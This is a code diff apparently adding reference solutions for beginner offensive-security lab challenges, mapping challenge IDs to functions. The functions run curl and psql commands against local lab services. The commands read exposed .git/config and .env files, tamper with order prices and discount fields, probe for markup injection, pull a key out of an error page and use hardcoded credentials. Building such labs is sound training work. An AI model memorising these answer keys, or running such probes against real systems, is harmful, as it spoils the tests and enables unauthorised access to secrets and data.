@@ -1573,6 +1573,144 @@ def offensive_linux_003(lab: Lab) -> dict[str, str]:
     }
 
 
+def offensive_nginx_001(lab: Lab) -> dict[str, str]:
+    return {
+        "git-config": lab.run("curl -s http://127.0.0.1:8080/.git/config"),
+        "old-page": lab.run("curl -s http://127.0.0.1:8080/index.html.bak"),
+        "env-file": lab.run("curl -s http://127.0.0.1:8080/.env"),
+    }
+
+
+def offensive_nginx_002(lab: Lab) -> dict[str, str]:
+    host = "curl -s -H 'Host: test.tea.example' http://127.0.0.1:8080"
+    return {
+        "test-site": lab.run(f"{host}/"),
+        "test-notes": lab.run(f"{host}/notes.txt"),
+        "staff-page": lab.run(f"{host}/staff/"),
+    }
+
+
+def offensive_nginx_003(lab: Lab) -> dict[str, str]:
+    return {
+        "editor-note": lab.run("curl -si http://127.0.0.1:8080/ | grep -i x-editor"),
+        "build-header": lab.run("curl -si http://127.0.0.1:8080/shop/ | grep -i x-build"),
+        "internal-statistics": lab.run("curl -s http://127.0.0.1:8083/"),
+    }
+
+
+def offensive_apache_001(lab: Lab) -> dict[str, str]:
+    # The configuration page also lists the realm, so only the note's line is taken.
+    return {
+        "config-dump": lab.run("curl -s http://127.0.0.1:8080/server-info | grep X-Archive-Note"),
+        "error-page": lab.run("curl -s http://127.0.0.1:8080/missing"),
+        "realm-name": lab.run("curl -si http://127.0.0.1:8080/office/ | grep -i www-auth"),
+    }
+
+
+def offensive_apache_002(lab: Lab) -> dict[str, str]:
+    return {
+        "press-draft": lab.run("curl -s http://127.0.0.1:8080/drafts/press-release.txt"),
+        "archive-listing": lab.run("curl -s http://127.0.0.1:8080/drafts/archive/2019-notes.txt"),
+        "review-comment": lab.run("curl -s http://127.0.0.1:8080/drafts/review.html"),
+    }
+
+
+def offensive_apache_003(lab: Lab) -> dict[str, str]:
+    return {
+        "post-office": lab.run("curl -s -X POST http://127.0.0.1:8080/office/index.html"),
+        "post-payroll": lab.run("curl -s -X POST http://127.0.0.1:8080/office/payroll.txt"),
+        "options-header": lab.run("curl -si -X OPTIONS http://127.0.0.1:8080/office/ | grep -i x-office"),
+    }
+
+
+def offensive_php_001(lab: Lab) -> dict[str, str]:
+    return {
+        "search-markup": lab.run("curl -sG --data-urlencode 'search=<b>' http://127.0.0.1:8080/"),
+        "comment-picture": lab.run(
+            "curl -s -d 'comment=<img src=x>' http://127.0.0.1:8080/comments >/dev/null; "
+            "curl -s http://127.0.0.1:8080/comments"
+        ),
+        "search-quote": lab.run("curl -sG --data-urlencode 'search=x\"y' http://127.0.0.1:8080/"),
+    }
+
+
+def offensive_php_002(lab: Lab) -> dict[str, str]:
+    return {
+        "hidden-price": lab.run("curl -s -d 'price=1&quantity=2&discount=0&level=customer' http://127.0.0.1:8080/order"),
+        "staff-level": lab.run("curl -s -d 'price=8&quantity=1&level=staff&discount=0' http://127.0.0.1:8080/order"),
+        "free-order": lab.run("curl -s -d 'price=8&quantity=1&level=customer&discount=8' http://127.0.0.1:8080/order"),
+    }
+
+
+def offensive_php_003(lab: Lab) -> dict[str, str]:
+    # The key comes from the report's error, so no command line carries a flag.
+    report = "curl -sg 'http://127.0.0.1:8080/report?month=13'"
+    return {
+        "report-key": lab.run(report),
+        "staff-note": lab.run(
+            f"k=$({report} | grep -o 'HACKIN{{[0-9a-f]*}}' | head -1); "
+            "curl -sg \"http://127.0.0.1:8080/staff?key=$k\""
+        ),
+        "support-reference": lab.run("curl -sg 'http://127.0.0.1:8080/staff?key=wrong'"),
+    }
+
+
+def offensive_postgresql_001(lab: Lab) -> dict[str, str]:
+    base = "psql -w -h 127.0.0.1 -U support -d shop -At -c"
+    return {
+        "staff-note": lab.run(f'{base} "SELECT note FROM sales.staff_notes WHERE id = 2"'),
+        "refund-case": lab.run(f'{base} "SELECT reason FROM sales.refunds WHERE id = 2"'),
+        "loyalty-code": lab.run(f'{base} "SELECT note FROM sales.customers WHERE id = 1"'),
+    }
+
+
+def offensive_postgresql_002(lab: Lab) -> dict[str, str]:
+    base = "psql -w -h 127.0.0.1 -U website -d shop -At -c"
+    # The catalog is read first, as a player would, so that the tables are found from it.
+    lab.run(f'{base} "SELECT table_name FROM information_schema.tables WHERE table_schema = \'archive\'"')
+    return {
+        "coupon-2019": lab.run(f'{base} "SELECT note FROM archive.coupons_2019"'),
+        "coupon-spring": lab.run(f'{base} "SELECT note FROM archive.coupons_spring"'),
+        "price-list": lab.run(f'{base} "SELECT note FROM archive.price_list_2018"'),
+    }
+
+
+def offensive_postgresql_003(lab: Lab) -> dict[str, str]:
+    base = "psql -w -h 127.0.0.1 -U website -d shop -At -c"
+    return {
+        "budget-note": lab.run(f'{base} "SELECT note FROM accounting.budget"'),
+        "salary-note": lab.run(f'{base} "SELECT note FROM accounting.salaries"'),
+        "audit-tag": lab.run(f'{base} "SELECT note FROM accounting.invoices WHERE id = 1"'),
+    }
+
+
+def offensive_nodejs_001(lab: Lab) -> dict[str, str]:
+    return {
+        "debug-config": lab.run("curl -s http://127.0.0.1:8080/debug/config"),
+        "debug-logs": lab.run("curl -s http://127.0.0.1:8080/debug/logs"),
+        "debug-users": lab.run("curl -s http://127.0.0.1:8080/debug/users"),
+    }
+
+
+def offensive_nodejs_002(lab: Lab) -> dict[str, str]:
+    return {
+        "old-orders": lab.run("curl -s http://127.0.0.1:8080/api/v1/orders"),
+        "old-user": lab.run("curl -s http://127.0.0.1:8080/api/v1/users/1"),
+        "old-report": lab.run("curl -s http://127.0.0.1:8080/api/v1/report"),
+    }
+
+
+def offensive_nodejs_003(lab: Lab) -> dict[str, str]:
+    login = "curl -s -X POST -H 'Content-Type: application/json' -d '{\"name\":\"lena\",\"password\":\"tea-garden-2026\"}' http://127.0.0.1:8080/login"
+    token = f"t=$({login} | sed 's/.*\"token\":\"\\([^\"]*\\)\".*/\\1/')"
+    return {
+        "support-code": lab.run(login),
+        # Only the note's field is printed, because the same answer also carries the support code.
+        "internal-note": lab.run(f'{token}; curl -s -H "Authorization: Bearer $t" http://127.0.0.1:8080/me | grep -o \'internalNote[^,]*\''),
+        "risk-note": lab.run(f'{token}; curl -s -H "Authorization: Bearer $t" http://127.0.0.1:8080/orders/2'),
+    }
+
+
 def offensive_lab(lab: Lab) -> dict[str, str]:
     lab.run(
         "mkdir -p /srv/offensive; touch /srv/offensive/complete /srv/offensive/evidence /srv/offensive/report"
@@ -1625,23 +1763,23 @@ SOLUTIONS: dict[str, Solution] = {
     "advanced-php-dynamic-code-001": php_dynamic_code,
     "advanced-nodejs-signed-state-001": nodejs_signed_state,
     "beginner-offensive-linux-001": offensive_linux_001,
-    "beginner-offensive-nginx-001": offensive_lab,
-    "beginner-offensive-apache-001": offensive_lab,
-    "beginner-offensive-php-001": offensive_lab,
-    "beginner-offensive-postgresql-001": offensive_lab,
-    "beginner-offensive-nodejs-001": offensive_lab,
+    "beginner-offensive-nginx-001": offensive_nginx_001,
+    "beginner-offensive-apache-001": offensive_apache_001,
+    "beginner-offensive-php-001": offensive_php_001,
+    "beginner-offensive-postgresql-001": offensive_postgresql_001,
+    "beginner-offensive-nodejs-001": offensive_nodejs_001,
     "beginner-offensive-linux-002": offensive_linux_002,
     "beginner-offensive-linux-003": offensive_linux_003,
-    "beginner-offensive-nginx-002": offensive_lab,
-    "beginner-offensive-nginx-003": offensive_lab,
-    "beginner-offensive-apache-002": offensive_lab,
-    "beginner-offensive-apache-003": offensive_lab,
-    "beginner-offensive-php-002": offensive_lab,
-    "beginner-offensive-php-003": offensive_lab,
-    "beginner-offensive-postgresql-002": offensive_lab,
-    "beginner-offensive-postgresql-003": offensive_lab,
-    "beginner-offensive-nodejs-002": offensive_lab,
-    "beginner-offensive-nodejs-003": offensive_lab,
+    "beginner-offensive-nginx-002": offensive_nginx_002,
+    "beginner-offensive-nginx-003": offensive_nginx_003,
+    "beginner-offensive-apache-002": offensive_apache_002,
+    "beginner-offensive-apache-003": offensive_apache_003,
+    "beginner-offensive-php-002": offensive_php_002,
+    "beginner-offensive-php-003": offensive_php_003,
+    "beginner-offensive-postgresql-002": offensive_postgresql_002,
+    "beginner-offensive-postgresql-003": offensive_postgresql_003,
+    "beginner-offensive-nodejs-002": offensive_nodejs_002,
+    "beginner-offensive-nodejs-003": offensive_nodejs_003,
     "intermediate-offensive-linux-001": offensive_lab,
     "intermediate-offensive-nginx-001": offensive_lab,
     "intermediate-offensive-apache-001": offensive_lab,
